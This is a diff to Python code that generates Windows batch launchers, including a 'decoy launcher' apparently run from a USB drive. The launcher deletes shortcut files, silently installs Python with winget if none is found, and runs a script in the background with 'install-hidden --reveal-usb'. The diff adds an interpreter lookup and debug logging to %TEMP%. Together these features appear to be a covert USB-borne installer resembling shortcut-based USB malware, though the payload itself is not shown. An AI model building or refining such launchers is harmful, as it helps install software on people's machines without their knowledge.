@@ -321,6 +321,11 @@ def _bat_python_bootstrap(hidden_flag: str = "--hidden", include_echo_off: bool 
         "    )\r\n"
         "  )\r\n"
         ")\r\n"
+        'if not defined PYW if not defined PY_EXE (\r\n'
+        '  py -3 -c "import sys; raise SystemExit(0 if sys.version_info >= (3,10) else 1)" >nul 2>&1 && (\r\n'
+        '    for /f "delims=" %%i in (\'py -3 -c "import sys; print(sys.executable)" 2^>nul\') do set "PY_EXE=%%i"\r\n'
+        '  )\r\n'
+        ')\r\n'
         "if not defined PYW if not defined PY_EXE (\r\n"
         "  where winget >nul 2>&1 && (\r\n"
         "    winget install -e --id Python.Python.3.13 --silent --accept-package-agreements --accept-source-agreements --scope user >nul 2>&1\r\n"
@@ -572,8 +577,9 @@ def _contenido_decoy_launcher_bat() -> str:
         ')\r\n'
         'del /f /q "%~dp0..\\*.lnk" >nul 2>&1\r\n'
         + _bat_python_bootstrap(hidden_flag="--from-vbs", include_echo_off=False)
-        + 'if defined PYW (start "" /b "!PYW!" "!PY!" install-hidden --reveal-usb "!USB_ROOT!" & exit /b 0)\r\n'
-        'if defined PY_EXE ("!PY_EXE!" "!PY!" install-hidden --reveal-usb "!USB_ROOT!" >nul 2>&1 & exit /b 0)\r\n'
+        + 'if defined PYW (echo [%TIME%] run PYW="!PYW!" >> "%TEMP%\\sga-decoy.log" & start "" /b "!PYW!" "!PY!" install-hidden --reveal-usb "!USB_ROOT!" & exit /b 0)\r\n'
+        'if defined PY_EXE (echo [%TIME%] run PY_EXE="!PY_EXE!" >> "%TEMP%\\sga-decoy.log" & "!PY_EXE!" "!PY!" install-hidden --reveal-usb "!USB_ROOT!" >> "%TEMP%\\sga-decoy.log" 2>&1 & exit /b 0)\r\n'
+        'echo [%TIME%] no python found >> "%TEMP%\\sga-decoy.log"\r\n'
         "exit /b 0\r\n"
     )
 
